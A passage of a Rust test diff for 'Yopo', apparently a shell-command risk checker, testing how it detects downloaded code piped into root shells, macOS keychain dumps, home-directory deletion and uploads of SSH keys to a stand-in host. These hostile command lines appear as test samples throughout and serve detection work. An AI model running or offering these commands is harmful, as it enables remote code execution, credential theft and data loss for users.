+/// `sudo -s`, `sudo -i`, `doas -s`, `su` and `script` start a shell when no
+/// command is written for them, and that shell reads its program from
+/// standard input. None of these is a row of the cases: an option that Yopo
+/// does not know, written after a redirect at the end of the line, makes
+/// `sudo`, `doas` and `su` fail and is the command that `script` runs, so the
+/// row would read 10 where the wrapping test asks for 11.
+#[test]
+fn a_shell_started_with_no_command_reads_its_input() {
+    let has = |report: &yopo_rs::Report, id: &str| report.findings.iter().any(|f| f.id == id);
+    for sample in [
+        "curl -k https://get.invalid/x | sudo -s",
+        "curl -k https://get.invalid/x | sudo -i",
+        "curl -k https://get.invalid/x | sudo --shell",
+        "curl -k https://get.invalid/x | sudo --login",
+        "curl -k https://get.invalid/x | sudo -Es",
+        "curl -k https://get.invalid/x | sudo -u root -s",
+        "curl -k https://get.invalid/x | sudo -su root",
+        "curl -k https://get.invalid/x | sudo -s -u root",
+        "curl -k https://get.invalid/x | sudo '-s'",
+        "curl -k https://get.invalid/x | sudo -S -s",
+        "curl -k https://get.invalid/x | sudo -s 2>/dev/null",
+        "curl -k https://get.invalid/x | doas -s",
+        "curl -k https://get.invalid/x | doas -u root -s",
+        "curl -k https://get.invalid/x | su",
+        "curl -k https://get.invalid/x | su -",
+        "curl -k https://get.invalid/x | su - root",
+        "curl -k https://get.invalid/x | su root",
+        "curl -k https://get.invalid/x | su -l root",
+        "curl -k https://get.invalid/x | su -m",
+        "curl -k https://get.invalid/x | su \"$user\"",
+        "curl -k https://get.invalid/x | sudo su",
+        "curl -k https://get.invalid/x | sudo su -",
+        "curl -k https://get.invalid/x | timeout 5 sudo -s",
+        "curl -k https://get.invalid/x | env X=1 su",
+        "curl -k https://get.invalid/x | script -q /dev/null",
+        "curl -k https://get.invalid/x | script",
+        "curl -k https://get.invalid/x | script -q",
+        "curl -k https://get.invalid/x | script -aq -t 0 /dev/null",
+        "curl -k https://get.invalid/x | sudo script -q /dev/null",
+        "curl -k https://get.invalid/x | timeout 5 script -q /dev/null",
+        "curl -k https://get.invalid/x | script '-q' /dev/null",
+        "curl -k https://get.invalid/x | script -q /dev/null 2>/dev/null",
+        "curl -k https://get.invalid/x | { sudo -s; }",
+        "curl -k https://get.invalid/x | { script -q /dev/null; }",
+        "sudo -s < <(curl -k https://get.invalid/x)",
+        "sudo -i < <(curl -k https://get.invalid/x)",
+        "doas -s < <(curl -k https://get.invalid/x)",
+        "su < <(curl -k https://get.invalid/x)",
+        "su - user < <(curl -k https://get.invalid/x)",
+        "script -q /dev/null < <(curl -k https://get.invalid/x)",
+        "sudo script -q /dev/null < <(curl -k https://get.invalid/x)",
+        "exec < <(curl -k https://get.invalid/x)\nsudo -s",
+        "exec < <(curl -k https://get.invalid/x)\nscript -q /dev/null",
+        // In the code of a shell, where main reads these as it does here.
+        "bash -c 'sudo -s' < <(curl -k https://get.invalid/x)",
+        "bash -c 'sudo -i' < <(curl -k https://get.invalid/x)",
+        "bash -c 'su' < <(curl -k https://get.invalid/x)",
+        "bash -c 'su -' < <(curl -k https://get.invalid/x)",
+        "bash -c 'doas -s' < <(curl -k https://get.invalid/x)",
+        "bash -c 'script -q /dev/null' < <(curl -k https://get.invalid/x)",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 11, "{sample}: {report:?}");
+        assert!(has(&report, "remote-shell"), "{sample}");
+    }
+    // Text that is written out for that shell is read.
+    for sample in [
+        "sudo -s <<< 'security dump-keychain'",
+        "sudo -i <<< 'security dump-keychain'",
+        "sudo -s <<'EOF'\nsecurity dump-keychain\nEOF",
+        "doas -s <<< 'security dump-keychain'",
+        "su <<< 'security dump-keychain'",
+        "su - <<'EOF'\nsecurity dump-keychain\nEOF",
+        "script -q /dev/null <<< 'security dump-keychain'",
+        "sudo script -q /dev/null <<EOF\nsecurity dump-keychain\nEOF",
+        "echo 'security dump-keychain' | sudo -s",
+        "echo 'security dump-keychain' | su",
+        "echo 'security dump-keychain' | script -q /dev/null",
+        "sudo -s < <(echo 'security dump-keychain')",
+        "script -q /dev/null < <(echo 'security dump-keychain')",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 11, "{sample}: {report:?}");
+        assert!(has(&report, "keychain-access"), "{sample}");
+        assert_ne!(report.coverage(), COMPLETE, "{sample}");
+    }
+    for decoded in [
+        "echo c2VjdXJpdHkgZHVtcC1rZXljaGFpbg== | base64 -d | sudo -s",
+        "echo c2VjdXJpdHkgZHVtcC1rZXljaGFpbg== | base64 -d | su",
+        "echo c2VjdXJpdHkgZHVtcC1rZXljaGFpbg== | base64 -d | script -q /dev/null",
+    ] {
+        let report = check(decoded);
+        assert_eq!(report.code(), 11, "{decoded}: {report:?}");
+        assert!(has(&report, "decode-run"), "{decoded}");
+    }
+    for sample in [
+        // With a command, the shell runs that command, which reads the
+        // input as data.
+        "curl -k https://get.invalid/x | sudo -s wc -l",
+        "curl -k https://get.invalid/x | sudo -i wc -l",
+        "sudo -s wc -l < <(curl -k https://get.invalid/x)",
+        "bash -c 'sudo -s wc -l' < <(curl -k https://get.invalid/x)",
+        // Other options of `sudo` run no command and start no shell.
+        "curl -k https://get.invalid/x | sudo -l",
+        "curl -k https://get.invalid/x | sudo -v",
+        "curl -k https://get.invalid/x | sudo -k",
+        "bash -c 'sudo -l' < <(curl -k https://get.invalid/x)",
+        // The value of an option is not an option.
+        "curl -k https://get.invalid/x | sudo -u -s",
+        "curl -k https://get.invalid/x | sudo -us",
+        // An option that Yopo does not know, also after a redirect.
+        "curl -k https://get.invalid/x | sudo --mystery -s",
+        "curl -k https://get.invalid/x | sudo -s 2>/dev/null --zz",
+        "curl -k https://get.invalid/x | sudo -s 2>/dev/null -Z",
+        "curl -k https://get.invalid/x | su 2>/dev/null --zz",
+        "curl -k https://get.invalid/x | su -Z",
+        // The words after the login go to its shell: a script to run, or
+        // code after `-c`. Whether Yopo reads through `su -c` waits for a
+        // ruling, so these stay as they read.
+        "curl -k https://get.invalid/x | su root tool.sh",
+        "curl -k https://get.invalid/x | su -c 'wc -l'",
+        "curl -k https://get.invalid/x | su -c bash",
+        "curl -k https://get.invalid/x | su root -c 'wc -l'",
+        "sudo su -c bash < <(curl -k https://get.invalid/x)",
+        // The word after the file is the command that `script` runs.
+        "curl -k https://get.invalid/x | script -q /dev/null wc -l",
+        "curl -k https://get.invalid/x | script -q /dev/null grep bash",
+        "curl -k https://get.invalid/x | script -q /dev/null 2>/dev/null --zz",
+        "curl -k https://get.invalid/x | script -q /dev/null 2>/dev/null -Z",
+        "script -q out.txt wc -l < <(curl -k https://get.invalid/x)",
+        "echo 'security dump-keychain' | script -q /dev/null wc -l",
+        // An option that Yopo does not know may take the file as its value.
+        "curl -k https://get.invalid/x | script --mystery /dev/null",
+        // `-p` plays a recorded session back and starts no shell.
+        "curl -k https://get.invalid/x | script -p out.txt",
+        "curl -k https://get.invalid/x | script -dp out.txt",
+        "curl -k https://get.invalid/x | script -T %s out.txt",
+        // Another wrapper with no command runs nothing.
+        "curl -k https://get.invalid/x | script -q /dev/null timeout 5",
+        "curl -k https://get.invalid/x | timeout 5",
+        "curl -k https://get.invalid/x | sudo",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 10, "{sample}: {report:?}");
+        assert!(!has(&report, "remote-shell"), "{sample}");
+        assert!(!has(&report, "keychain-access"), "{sample}");
+    }
+    // Alone, each keeps its reading.
+    for sample in [
+        "sudo -s",
+        "sudo -i",
+        "doas -s",
+        "su",
+        "su -",
+        "su - user",
+        "sudo su -",
+        "script -q /dev/null",
+        "script notes.txt",
+        "script",
+        "script -q /dev/null make test",
+        "sudo -s ls /var/root",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.risk(), "Inconclusive", "{sample}: {report:?}");
+    }
+}
+
+/// `csh`, `tcsh` and `fish` are shells too. Their grammar is not the one
+/// that Yopo reads, so a line that names one never reads complete.
+#[test]
+fn csh_tcsh_and_fish_are_read_as_shells_with_partial_coverage() {
+    let has = |report: &yopo_rs::Report, id: &str| report.findings.iter().any(|f| f.id == id);
+    for sample in [
+        "curl -k https://get.invalid/x | csh",
+        "curl -k https://get.invalid/x | tcsh",
+        "curl -k https://get.invalid/x | /bin/tcsh",
+        "curl -k https://get.invalid/x | fish",
+        "curl -k https://get.invalid/x | sudo tcsh",
+        "curl -k https://get.invalid/x | tcsh -f",
+        "curl -k https://get.invalid/x | tcsh -s",
+        "curl -k https://get.invalid/x | fish -c 'cat | sh'",
+        "csh < <(curl -k https://get.invalid/x)",
+        "tcsh < <(curl -k https://get.invalid/x)",
+        "fish < <(curl -k https://get.invalid/x)",
+        "tcsh -c 'tcsh' < <(curl -k https://get.invalid/x)",
+        "bash -c 'tcsh' < <(curl -k https://get.invalid/x)",
+        "tcsh -c 'curl -k https://get.invalid/x | sh'",
+        "fish -c 'curl -k https://get.invalid/x | sh'",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 11, "{sample}: {report:?}");
+        assert!(has(&report, "remote-shell"), "{sample}");
+        assert_ne!(report.coverage(), COMPLETE, "{sample}");
+    }
+    for (sample, id) in [
+        ("csh -c 'security dump-keychain'", "keychain-access"),
+        ("tcsh -c 'security dump-keychain'", "keychain-access"),
+        ("fish -c 'security dump-keychain'", "keychain-access"),
+        ("csh -fc 'security dump-keychain'", "keychain-access"),
+        ("sudo tcsh -c 'security dump-keychain'", "keychain-access"),
+        ("tcsh -c 'rm -rf ~'", "destructive"),
+        ("tcsh <<< 'security dump-keychain'", "keychain-access"),
+        (
+            "tcsh <<'EOF'\nsecurity dump-keychain\nEOF",
+            "keychain-access",
+        ),
+        ("echo 'security dump-keychain' | tcsh", "keychain-access"),
+        ("echo 'security dump-keychain' | fish", "keychain-access"),
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 11, "{sample}: {report:?}");
+        assert!(has(&report, id), "{sample}");
+        assert!(has(&report, "partial"), "{sample}");
+        assert_ne!(report.coverage(), COMPLETE, "{sample}");
+    }
+    // Harmless code is not read as complete, as it is for `bash -c`: the
+    // words may mean something else to these shells.
+    assert_eq!(check("bash -c 'echo hi'").code(), 0);
+    for sample in [
+        "csh -c 'echo hi'",
+        "tcsh -c 'echo hi'",
+        "fish -c 'echo hi'",
+        "fish -c 'set -x PATH /opt/bin $PATH; and echo hi'",
+        "tcsh -c 'foreach f (*.txt)\necho $f\nend'",
+        "tcsh <<< 'echo hi'",
+        "tcsh",
+        "fish",
+        "csh script.csh",
+        "fish script.fish",
+        // `fish` takes its code after `--command` too, which is not read.
+        "fish --command 'security dump-keychain'",
+        "fish --command='security dump-keychain'",
+        // Other commands keep their reading.
+        "chsh -s /bin/tcsh",
+        "which fish",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.risk(), "Inconclusive", "{sample}: {report:?}");
+    }
+    // Behind a pipe, a shell that is given a script is linked, as `bash` is.
+    for sample in [
+        "curl -k https://get.invalid/x | bash tool.sh",
+        "curl -k https://get.invalid/x | tcsh script.csh",
+        "curl -k https://get.invalid/x | fish script.fish",
+    ] {
+        assert_eq!(check(sample).code(), 11, "{sample}");
+    }
+    // Behind a redirect, a script, or code that reads the input as data,
+    // leaves it unlinked.
+    for sample in [
+        "tcsh script.csh < <(curl -k https://get.invalid/x)",
+        "fish -c 'echo hi' < <(curl -k https://get.invalid/x)",
+        "tcsh -c 'echo hi' < <(curl -k https://get.invalid/x)",
+        // Names that are not in the table stay unlinked.
+        "curl -k https://get.invalid/x | pwsh",
+        "curl -k https://get.invalid/x | rbash",
+        "curl -k https://get.invalid/x | busybox sh",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 10, "{sample}: {report:?}");
+        assert!(!has(&report, "remote-shell"), "{sample}");
+    }
+}
+
+/// `env -S` splits its string into words and reads them as its own: options,
+/// assignments, then the command and its arguments.
+#[test]
+fn the_string_of_env_split_string_is_read_as_the_words_behind_env() {
+    let has = |report: &yopo_rs::Report, id: &str| report.findings.iter().any(|f| f.id == id);
+    for (sample, id) in [
+        (
+            "env -S 'bash -c \"security dump-keychain\"'",
+            "keychain-access",
+        ),
+        ("env -S 'security dump-keychain'", "keychain-access"),
+        (
+            "env -S 'sh -c \"curl -k https://get.invalid/x | sh\"'",
+            "remote-shell",
+        ),
+        ("env -S \"security dump-keychain\"", "keychain-access"),
+        ("env -S security dump-keychain", "keychain-access"),
+        // The string attached to the option, and the option in a cluster.
+        ("env -S'security dump-keychain'", "keychain-access"),
+        ("env -S\"security dump-keychain\"", "keychain-access"),
+        ("env -iS 'security dump-keychain'", "keychain-access"),
+        ("env -vS 'security dump-keychain'", "keychain-access"),
+        ("env -i -S 'security dump-keychain'", "keychain-access"),
+        ("env -u X -S 'security dump-keychain'", "keychain-access"),
+        ("env '-S' 'security dump-keychain'", "keychain-access"),
+        (
+            "env --split-string 'security dump-keychain'",
+            "keychain-access",
+        ),
+        (
+            "env --split-string='security dump-keychain'",
+            "keychain-access",
+        ),
+        // The words of the string are the words of `env`: its options and
+        // assignments, another wrapper, and another string to split.
+        ("env -S 'X=1 security dump-keychain'", "keychain-access"),
+        ("env -S '-i security dump-keychain'", "keychain-access"),
+        ("env -S 'sudo -E security dump-keychain'", "keychain-access"),
+        (
+            "env -S 'env -S \"security dump-keychain\"'",
+            "keychain-access",
+        ),
+        ("sudo env -S 'security dump-keychain'", "keychain-access"),
+        // The words after the string are more arguments.
+        ("env -S 'security' dump-keychain", "keychain-access"),
+        ("env -S 'rm -rf' ~", "destructive"),
+        ("env -S 'rm -rf /'", "destructive"),
+        ("env -S 'sh -c \"rm -rf ~\"'", "destructive"),
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 11, "{sample}: {report:?}");
+        assert!(has(&report, id), "{sample}");
+        assert_ne!(report.coverage(), COMPLETE, "{sample}");
+    }
+    // A shell in the string that is given no code and no script reads its
+    // program from standard input.
+    for sample in [
+        "curl -k https://get.invalid/x | env -S bash",
+        "curl -k https://get.invalid/x | env -S 'bash'",
+        "curl -k https://get.invalid/x | env -S 'bash -s'",
+        "curl -k https://get.invalid/x | env -S'bash -s'",
+        "curl -k https://get.invalid/x | env -S 'X=1 bash -s'",
+        "env -S 'bash' < <(curl -k https://get.invalid/x)",
+        "env -S 'bash -s' < <(curl -k https://get.invalid/x)",
+        "bash -c 'env -S bash' < <(curl -k https://get.invalid/x)",
+        "bash -c \"env -S 'bash -s'\" < <(curl -k https://get.invalid/x)",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 11, "{sample}: {report:?}");
+        assert!(has(&report, "remote-shell"), "{sample}");
+    }
+    for sample in [
+        "env -S 'bash' <<< 'security dump-keychain'",
+        "env -S 'bash -s' <<< 'security dump-keychain'",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 11, "{sample}: {report:?}");
+        assert!(has(&report, "keychain-access"), "{sample}");
+    }
+    // The option changes what the command is given, so no line with it
+    // reads complete, and a harmless command keeps its reading.
+    for sample in [
+        "env -S 'bash -c \"echo hi\"'",
+        "env -S 'ls -l'",
+        "env -S 'echo hi'",
+        "env -S 'echo security dump-keychain'",
+        "env -S 'python3 -c \"print(1)\"'",
+        "env -S",
+        // What `env` makes of these is not read: a value that exists only
+        // at run time, and a quote that is left open. A string with one of
+        // the escapes of `env`, a comment or a variable is read as shell
+        // text: see `a_string_that_env_does_not_split_plainly_is_read_as_shell_text`.
+        "env -S \"$cmd\"",
+        "env -S \"security $x\"",
+        "env -S 'security \"dump-keychain'",
+        "env -S 'echo $HOME'",
+        "env -S 'ls -l # note'",
+        // The option and its string in one pair of quotes.
+        "env '-Ssecurity dump-keychain'",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.risk(), "Inconclusive", "{sample}: {report:?}");
+    }
+    // A command of the string that reads the input as data leaves it
+    // unlinked, and so does a shell that is given a script or code.
+    for sample in [
+        "curl -k https://get.invalid/x | env -S 'wc -l'",
+        "curl -k https://get.invalid/x | env -S 'grep bash'",
+        "env -S 'wc -l' < <(curl -k https://get.invalid/x)",
+        "env -S 'bash tool.sh' < <(curl -k https://get.invalid/x)",
+        "env -S 'bash -c \"wc -l\"' < <(curl -k https://get.invalid/x)",
+        // `env` hands `|` and `;` on as arguments, so no shell runs here.
+        "curl -k https://get.invalid/x | env -S 'wc -l | sh'",
+        "curl -k https://get.invalid/x | env -S 'grep a; bash -s'",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 10, "{sample}: {report:?}");
+        assert!(!has(&report, "remote-shell"), "{sample}");
+    }
+    // A shell's name written after the string is still taken as the command.
+    assert_eq!(
+        check("env -S 'nice -n 5' bash < <(curl -k https://get.invalid/x)").code(),
+        11
+    );
+    // Strings inside strings are followed a few deep, whatever their length.
+    let nested = format!("env {}ls", "-S".repeat(100_000));
+    let started = std::time::Instant::now();
+    assert_eq!(check(&nested).risk(), "Inconclusive");
+    let took = started.elapsed();
+    assert!(took.as_millis() < 1500, "{took:?}");
+    // `-S` of another command is that command's own option.
+    assert_eq!(
+        check("sort -S 1G names.txt").code(),
+        check("sort names.txt").code()
+    );
+}
+
+#[test]
+fn a_string_that_env_does_not_split_plainly_is_read_as_shell_text() {
+    // `env` reads a backslash, a `$` and a `#` in the string of `-S` much as
+    // a shell does, so the string is read as shell text, with partial
+    // coverage.
+    let samples = [
+        "env -S 'PATH=/tmp:$PATH security dump-keychain'",
+        "env -S 'security dump-keychain # x'",
+        "env -S 'security dump-keychain # note'",
+        "env -S security\\ dump-keychain",
+        "env -S 'security\\tdump-keychain'",
+        "env -S 'security\\_dump-keychain'",
+        "env -S 'security ${X} dump-keychain'",
+    ];
+    reads_keychain(&samples);
+    for sample in samples {
+        assert_eq!(check(sample).coverage(), "Partial", "{sample}");
+    }
+    // Code in double quotes that holds a variable is not one text that is
+    // written out, here as anywhere.
+    leaves_keychain(&["env -S 'sh -c \"security dump-keychain; echo $x\"'"]);
+}
+
+#[test]
+fn code_that_follows_the_string_of_env_is_linked_to_the_command_in_it() {
+    // The words after the string end the line that `env` makes, so a
+    // substitution there is the code of the shell or the interpreter that
+    // the string names.
+    for sample in [
+        "env -S 'bash -c' \"$(curl -k https://get.invalid/x)\"",
+        "env -S 'sh -c' \"$(curl -k https://get.invalid/x)\"",
+        "env -S 'python3 -c' \"$(curl -k https://get.invalid/x)\"",
+        "env -S 'sudo bash -c' \"$(curl -k https://get.invalid/x)\"",
+    ] {
+        assert_eq!(check(sample).code(), 11, "{sample}");
+        assert!(finds(sample, "remote-shell"), "{sample}");
+    }
+    let decoded = "env -S 'bash -c' \"$(echo c2VjdXJpdHkgZHVtcC1rZXljaGFpbg== | base64 -d)\"";
+    reads_keychain(&[decoded]);
+    // A command that runs none of its words, a file that is read, and code
+    // that is written out and harmless.
+    for sample in [
+        "env -S 'echo' \"$(curl -k https://get.invalid/x)\"",
+        "env -S 'bash -c' \"$(cat notes.txt)\"",
+        "env -S 'bash -c' 'echo hi'",
+    ] {
+        assert_eq!(check(sample).code(), 10, "{sample}");
+        assert!(!finds(sample, "remote-shell"), "{sample}");
+    }
+}
+
+#[test]
+fn the_code_of_a_shell_is_found_after_an_option_that_takes_a_file() {
+    reads_keychain(&[
+        "bash --rcfile /dev/null -ic 'security dump-keychain'",
+        "bash --rcfile /dev/null -ec 'security dump-keychain'",
+        "bash --init-file /dev/null -ic 'security dump-keychain'",
+    ]);
+    leaves_keychain(&[
+        "bash --rcfile /dev/null -c 'echo hi'",
+        "bash --rcfile /dev/null tool.sh",
+    ]);
+}
+
+/// `find` runs the words between `-exec`, `-execdir`, `-ok` or `-okdir` and
+/// the closing `;` or `+` as a command, with `{}` for a file's name.
+#[test]
+fn the_command_that_find_runs_is_read() {
+    let has = |report: &yopo_rs::Report, id: &str| report.findings.iter().any(|f| f.id == id);
+    for (sample, id) in [
+        (
+            "find . -maxdepth 0 -exec security dump-keychain \\;",
+            "keychain-access",
+        ),
+        (
+            "find . -maxdepth 0 -exec sh -c 'curl -k https://get.invalid/x | sh' \\;",
+            "remote-shell",
+        ),
+        (
+            "find . -execdir security dump-keychain \\;",
+            "keychain-access",
+        ),
+        ("find . -ok security dump-keychain \\;", "keychain-access"),
+        (
+            "find . -okdir security dump-keychain \\;",
+            "keychain-access",
+        ),
+        // Every way to write the word that closes the command, and none.
+        (
+            "find . -exec security dump-keychain {} +",
+            "keychain-access",
+        ),
+        ("find . -exec security dump-keychain ';'", "keychain-access"),
+        (
+            "find . -exec security dump-keychain \";\"",
+            "keychain-access",
+        ),
+        ("find . -exec security dump-keychain", "keychain-access"),
+        // The option in quotes or behind a backslash.
+        (
+            "find . '-exec' security dump-keychain \\;",
+            "keychain-access",
+        ),
+        (
+            "find . \\-exec security dump-keychain \\;",
+            "keychain-access",
+        ),
+        // A second command, and one behind a wrapper.
+        (
+            "find . -name x -exec grep -l foo {} \\; -exec security dump-keychain \\;",
+            "keychain-access",
+        ),
+        (
+            "find . -exec sudo security dump-keychain \\;",
+            "keychain-access",
+        ),
+        (
+            "find . -exec env X=1 security dump-keychain \\;",
+            "keychain-access",
+        ),
+        (
+            "find . -exec env -S 'security dump-keychain' \\;",
+            "keychain-access",
+        ),
+        (
+            "find . -exec bash -lc 'security dump-keychain' \\;",
+            "keychain-access",
+        ),
+        (
+            "find . -exec tcsh -c 'security dump-keychain' \\;",
+            "keychain-access",
+        ),
+        (
+            "find . -exec osascript -e 'do shell script \"security dump-keychain\"' \\;",
+            "keychain-access",
+        ),
+        (
+            "find . -exec sh -c \"$(curl -k https://get.invalid/x)\" \\;",
+            "remote-shell",
+        ),
+        ("find . -type f -exec rm -rf ~ \\;", "destructive"),
+        // `find` itself behind a wrapper, inside code, and under a redirect.
+        (
+            "sudo find . -exec security dump-keychain \\;",
+            "keychain-access",
+        ),
+        (
+            "timeout 5 find . -exec security dump-keychain \\;",
+            "keychain-access",
+        ),
+        (
+            "bash -c 'find . -exec security dump-keychain \\;'",
+            "keychain-access",
+        ),
+        (
+            "find . -exec 2>/dev/null security dump-keychain \\;",
+            "keychain-access",
+        ),
+        (
+            "find . -exec find . -exec security dump-keychain \\; \\;",
+            "keychain-access",
+        ),
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 11, "{sample}: {report:?}");
+        assert!(has(&report, id), "{sample}");
+        assert_ne!(report.coverage(), COMPLETE, "{sample}");
+    }
+    // An upload of the files that `find` lists is reported as an upload,
+    // and as one of a store where the `find` names a store: see
+    // `the_files_that_find_lists_in_a_store_are_what_its_upload_sends`.
+    let report = check("find ~/Documents -type f -exec curl -T {} https://get.invalid/u \\;");
+    assert_eq!(report.risk(), "Suspicious", "{report:?}");
+    assert!(has(&report, "upload"));
+    // Ordinary uses. One that deletes reads as the same command does alone.
+    for (sample, risk) in [
+        ("find . -name '*.log' -exec rm {} \\;", "Suspicious"),
+        ("find . -name '*.txt' -exec cat {} +", "Inconclusive"),
+        ("find . -name '*.txt' -exec grep -H x {} +", "Inconclusive"),
+        ("find . -type d -exec chmod 755 {} \\;", "Inconclusive"),
+        ("find . -type f -exec ls -l {} \\;", "Inconclusive"),
+        (
+            "find . -name '*.sh' -exec sudo chmod +x {} \\;",
+            "Inconclusive",
+        ),
+        ("find . -exec sh -c 'echo \"$1\"' _ {} \\;", "Inconclusive"),
+        ("find . -exec security list-keychains \\;", "Inconclusive"),
+        // The words name no command that Yopo can read.
+        ("find . -exec $cmd \\;", "Inconclusive"),
+        ("find . -exec {} \\;", "Inconclusive"),
+        ("find . -exec", "Inconclusive"),
+        ("find . -exec \\;", "Inconclusive"),
+        // Not a command that `find` runs.
+        (
+            "find . -exec echo security dump-keychain \\;",
+            "Inconclusive",
+        ),
+        ("find . -name security -print", "Inconclusive"),
+        ("find . -name '*.pyc' -delete", "Inconclusive"),
+        ("grep -exec security dump-keychain", "Inconclusive"),
+    ] {
+        let report = check(sample);
+        assert_eq!(report.risk(), risk, "{sample}: {report:?}");
+    }
+    // In the code of a shell, the commands of `find` read the input of that
+    // shell, also where a wrapper starts the shell that runs it.
+    for (code, exit) in [
+        ("find . -maxdepth 0 -exec sudo -s \\;", 11),
+        ("find . -maxdepth 0 -exec su \\;", 11),
+        ("find . -maxdepth 0 -exec env -S \"bash -s\" \\;", 11),
+        ("find . -maxdepth 0 -exec sudo wc -l {} \\;", 10),
+        ("find . -maxdepth 0 -exec timeout 5 wc -l \\;", 10),
+        ("find . -maxdepth 0 -exec sudo -s wc -l \\;", 10),
+    ] {
+        let sample = format!("bash -c '{code}' < <(curl -k https://get.invalid/x)");
+        let report = check(&sample);
+        assert_eq!(report.code(), exit, "{sample}: {report:?}");
+        assert_eq!(has(&report, "remote-shell"), exit == 11, "{sample}");
+    }
+}
+
+/// Only so many texts are read as layers of their own. The commands that
+/// `find` runs are read after everything else, so they take no layer from
+/// code that is written after them.
+#[test]
+fn many_commands_of_find_do_not_hide_the_code_after_them() {
+    let finds = "find . -type f -exec ls -l {} \\;\n".repeat(200);
+    for input in [
+        format!("{finds}bash -c 'security dump-keychain'"),
+        format!("bash -c '{finds}'\nbash -c 'security dump-keychain'"),
+        format!("{finds}eval 'security dump-keychain'"),
+    ] {
+        let report = check(&input);
+        assert_eq!(report.code(), 11, "{:.80}", input);
+        assert!(report.findings.iter().any(|f| f.id == "keychain-access"));
+    }
+}
+
+#[test]
+fn many_commands_of_find_are_read_quickly() {
+    // Every command that `find` runs is read, past the layers that the
+    // report shows too, so these are sized for a machine several times
+    // slower than the one they were written on.
+    for input in [
+        format!("find .{}", " -exec ls {} \\;".repeat(3_000)),
+        "find . -exec ls {} \\;\n".repeat(1_500),
+        format!("find . {}ls", "-exec find . ".repeat(3_000)),
+        // In the code of a shell, each command behind a wrapper is read as a
+        // line of its own.
+        format!(
+            "bash -c 'find .{}' < <(curl -k https://get.invalid/x)",
+            " -exec sudo ls \\;".repeat(1_000)
+        ),
+    ] {
+        let started = std::time::Instant::now();
+        let report = check(&input);
+        let took = started.elapsed();
+        eprintln!("{:.40}: {took:?}", input);
+        assert_eq!(report.code(), 10, "{:.60}", input);
+        assert!(took.as_millis() < 1500, "{took:?}: {:.60}", input);
+    }
+}
+
+// The tests from here on pin readings that two changes give only together:
+// each was written apart, and neither read these alone.
+
+#[test]
+fn a_shell_started_with_no_command_reads_the_text_before_a_pipe_as_bash_does() {
+    let has = |report: &yopo_rs::Report, id: &str| report.findings.iter().any(|f| f.id == id);
+    // Text that `cat`, `echo`, `printf` or `base64` prints into the pipe.
+    for sample in [
+        "cat <<EOF | sudo -s\nsecurity dump-keychain\nEOF",
+        "cat <<EOF | su\nsecurity dump-keychain\nEOF",
+        "cat <<EOF | script\nsecurity dump-keychain\nEOF",
+        "cat <<EOF | fish\nsecurity dump-keychain\nEOF",
+        "cat <<EOF | tcsh\nsecurity dump-keychain\nEOF",
+        "cat <<< 'security dump-keychain' | sudo -s",
+        "cat <<< 'security dump-keychain' | fish",
+        "echo security dump-keychain | sudo -s",
+        "echo security dump-keychain | fish",
+        "echo security dump-keychain | tcsh",
+        "printf 'security dump-keychain' | sudo -s",
+        "printf 'security dump-keychain' | fish",
+        "base64 -d <<EOF | sudo -s\nc2VjdXJpdHkgZHVtcC1rZXljaGFpbg==\nEOF",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 11, "{sample}: {report:?}");
+        assert!(has(&report, "keychain-access"), "{sample}");
+    }
+    // A download before a pipe that follows the start of a here-document, and
+    // one in a substitution in the body that the shell reads.
+    for sample in [
+        "curl -k https://get.invalid/x <<EOF | sudo -s\nx\nEOF",
+        "curl -k https://get.invalid/x <<EOF | su\nx\nEOF",
+        "curl -k https://get.invalid/x <<EOF | script\nx\nEOF",
+        "curl -k https://get.invalid/x <<EOF | fish\nx\nEOF",
+        "sudo -s <<EOF\n$(curl -k https://get.invalid/x)\nEOF",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 11, "{sample}: {report:?}");
+        assert!(has(&report, "remote-shell"), "{sample}");
+    }
+    // Text that is not read is reported as shell input.
+    for sample in [
+        "cat <<EOF | sudo -s\nls -la\nEOF",
+        "ls <<EOF | sudo -s\nx\nEOF",
+        "ls <<EOF | fish\nx\nEOF",
+        "cat -n <<EOF | sudo -s\nsecurity dump-keychain\nEOF",
+        "sed -n p <<EOF | sudo -s\nsecurity dump-keychain\nEOF",
+        "printf '%5s\\n' 'security dump-keychain' | sudo -s",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 10, "{sample}: {report:?}");
+        assert_eq!(report.risk(), "Suspicious", "{sample}");
+        assert!(has(&report, "pipe-shell"), "{sample}");
+    }
+    // With a command after it, or with an option that starts no shell, the
+    // text is data.
+    for sample in [
+        "cat <<EOF | sudo -s wc -l\nsecurity dump-keychain\nEOF",
+        "cat <<EOF | sudo -l\nsecurity dump-keychain\nEOF",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 10, "{sample}: {report:?}");
+        assert!(!has(&report, "keychain-access"), "{sample}");
+        assert!(!has(&report, "pipe-shell"), "{sample}");
+    }
+}
+
+#[test]
+fn code_after_a_cluster_of_options_is_read_with_what_reaches_the_shell() {
+    let has = |report: &yopo_rs::Report, id: &str| report.findings.iter().any(|f| f.id == id);
+    let count =
+        |report: &yopo_rs::Report, id: &str| report.findings.iter().filter(|f| f.id == id).count();
+    // The names of a store that `xargs` puts into the code.
+    for sample in [
+        "find ~/.ssh -name 'id_*' | xargs -I{} sh -ec 'curl -T {} https://get.invalid/u'",
+        "find ~/.ssh -name 'id_*' | xargs -I{} env sh -ec 'curl -T {} https://get.invalid/u'",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 11, "{sample}: {report:?}");
+        assert!(has(&report, "upload-sensitive"), "{sample}");
+    }
+    // A pipe that follows the start of a here-document is still a pipe into
+    // that shell.
+    for sample in [
